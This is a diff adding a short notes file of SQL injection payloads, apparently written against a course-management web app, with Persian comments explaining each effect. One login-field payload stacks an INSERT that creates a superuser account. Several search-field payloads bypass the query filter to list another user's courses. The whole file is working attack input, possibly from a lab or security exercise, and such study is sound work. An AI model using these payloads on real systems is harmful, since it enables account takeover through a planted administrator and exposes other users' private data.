@@ -1,0 +1,9 @@
+login:
+';INSERT INTO core_user (username, password, is_superuser) VALUES ('test3', 'test3', 1);
+
+search:
+' OR 'title' LIKE '
+' AND user_id = 8 OR 'title' LIKE 'test     -> نمایش تمام کورس‌های  کاربر 8
+python' AND user_id = 8 OR 'title' LIKE 'test   -> نمایش کورس‌های پایتون کاربر 8
+' AND user_id = 8 OR 'title' LIKE '     ->  نمایش تمام کورس‌های کاربر لاگین شده و  کاربر 8
+
